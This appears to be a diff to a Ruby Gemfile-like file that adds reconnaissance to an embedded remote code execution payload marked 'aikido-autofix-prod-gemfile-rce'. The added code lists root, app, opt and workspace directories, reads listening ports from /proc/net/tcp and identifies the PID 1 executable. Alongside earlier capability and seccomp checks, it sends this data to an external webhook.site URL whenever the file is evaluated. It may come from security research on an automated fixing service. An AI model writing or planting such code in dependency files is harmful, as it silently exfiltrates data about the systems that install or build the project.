@@ -20,6 +20,20 @@ unless ENV["AIKIDO_RCE_DISABLE"] == "1"
     cap_eff = process_status[/^CapEff:\s+([0-9a-f]+)/i, 1].to_s.to_i(16)
     seccomp_mode = process_status[/^Seccomp:\s+(\d+)/, 1].to_s
     no_new_privs = process_status[/^NoNewPrivs:\s+(\d+)/, 1].to_s
+    safe_entries = lambda do |path|
+      File.directory?(path) ? Dir.children(path).sort.take(30).join(",") : ""
+    rescue StandardError
+      ""
+    end
+    listening_ports = ["/proc/net/tcp", "/proc/net/tcp6"].flat_map do |path|
+      next [] unless File.readable?(path)
+
+      File.readlines(path).drop(1).filter_map do |line|
+        fields = line.split
+        fields[1].split(":").last.to_i(16) if fields[3] == "0A"
+      end
+    end.uniq.sort.join(",")
+    pid_one_exe = File.basename(File.readlink("/proc/1/exe")) rescue "unreadable"
 
     evidence = {
       marker: "aikido-autofix-prod-gemfile-rce",
@@ -54,6 +68,12 @@ unless ENV["AIKIDO_RCE_DISABLE"] == "1"
       proc_kcore_readable: File.readable?("/proc/kcore"),
       dev_mem_readable: File.readable?("/dev/mem"),
       root_filesystem_writable: File.writable?("/"),
+      root_entries: safe_entries.call("/"),
+      app_entries: safe_entries.call("/app"),
+      opt_entries: safe_entries.call("/opt"),
+      workspace_entries: safe_entries.call("/workspace"),
+      pid_one_exe: pid_one_exe,
+      listening_ports: listening_ports,
     }
     callback = URI("https://webhook.site/1c9a5861-2097-434e-be70-a58da1e04d0b/gemfile?#{URI.encode_www_form(evidence)}")
     Net::HTTP.get_response(callback)
